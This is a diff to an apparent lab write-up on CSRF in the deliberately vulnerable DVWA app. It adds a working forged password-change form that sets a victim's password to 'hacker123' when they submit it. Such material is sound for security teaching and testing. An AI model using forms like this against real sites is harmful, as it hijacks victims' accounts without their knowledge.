@@ -73,8 +73,38 @@ The browser cannot recognize that the img src tag is composed by a reliable imag
 
 * Low Security
 
+Look at the page source, we can see this piece of code:
 
 
+```
+<form action="# method="GET">
+			New password:<br />
+			<input type="password" AUTOCOMPLETE="off" name="password_new"<br />
+			Confirm new password:<br />
+			<input type="password" AUTOCOMPLETE="off" name="password_conf" <br />
+			<br />
+			<input type="submit" value="Change" name="Change">
+
+		</form>
+
+```
+
+Now, all an attacker needs to do is change this form and send it to victim.
+
+
+```
+<form action="http://host/DVWA-master/vulnerabilities/csrf/" method="GET">
+			New password:<br />
+			<input type="password" name="password_new" value="hacker123"><br />
+			Confirm new password:<br />
+			<input type="password" name="password_conf" value="hacker123"><br />
+			<br />
+			<input type="submit" value="Change" name="Change">
+
+		</form>
+```
+
+Now, after the victim access this page and submits this request, the new value of the password will be **hacker123**
 # Resources
 
 * https: //www.owasp.org/index.php/Cross-Site_Request_Forgery_(CSRF)
